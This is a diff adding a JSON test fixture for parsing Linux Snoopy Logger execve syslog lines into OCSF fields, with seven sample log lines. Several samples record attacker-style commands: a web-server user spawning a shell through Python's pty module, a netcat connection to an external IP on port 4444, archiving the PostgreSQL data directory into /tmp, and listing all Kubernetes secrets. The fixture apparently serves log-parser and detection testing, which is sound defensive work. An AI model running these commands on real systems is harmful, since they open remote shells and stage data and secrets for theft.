@@ -1,0 +1,23 @@
+{
+  "id": "linux_snoopy_exec_syslog",
+  "category": "gsec_syslog_appliances_os",
+  "vendor": "Snoopy Logger",
+  "description": "Google SecOps [SNOOPY_LOGGER] (SYSLOG) — Linux Snoopy Logger execve audit [uid:... filename:...]: cmdline syslog",
+  "expected_format": "syslog",
+  "expected_class_uids": [
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "process.name"
+  ],
+  "samples": [
+    "<86>Nov 28 14:22:01 app-prod-01.corp.example.com snoopy[18422]: [uid:1000 username:alice sid:18400 tty:/dev/pts/0 cwd:/home/alice filename:/usr/bin/curl]: curl -sSL https://releases.example.com/setup.sh",
+    "<86>Nov 28 14:22:07 app-prod-01.corp.example.com snoopy[18455]: [uid:33 username:www-data sid:1204 tty:(none) cwd:/var/www/html filename:/usr/bin/python3]: python3 -c import pty; pty.spawn('/bin/sh')",
+    "<86>Nov 28 14:22:13 db-prod-01.corp.example.com snoopy[19102]: [uid:0 username:root sid:19088 tty:/dev/pts/1 cwd:/root filename:/usr/bin/tar]: tar -czf /tmp/pg_dump.tar.gz /var/lib/postgresql",
+    "<86>Nov 28 14:22:19 bastion-01.corp.example.com snoopy[20112]: [uid:1005 username:eve sid:20100 tty:/dev/pts/2 cwd:/tmp filename:/usr/bin/nc]: nc -nv 203.0.113.199 4444",
+    "<86>Nov 28 14:22:25 app-prod-02.corp.example.com snoopy[20410]: [uid:0 username:root sid:20390 tty:/dev/pts/0 cwd:/etc/ssh filename:/usr/bin/chmod]: chmod 600 /root/.ssh/authorized_keys",
+    "<86>Nov 28 14:22:31 web-prod-01.corp.example.com snoopy[21004]: [uid:1001 username:deploy sid:20990 tty:(none) cwd:/opt/app filename:/usr/bin/systemctl]: systemctl restart nginx.service",
+    "<86>Nov 28 14:22:38 k8s-worker-01.corp.example.com snoopy[21512]: [uid:0 username:root sid:21500 tty:/dev/pts/0 cwd:/root filename:/usr/bin/kubectl]: kubectl get secrets --all-namespaces"
+  ]
+}
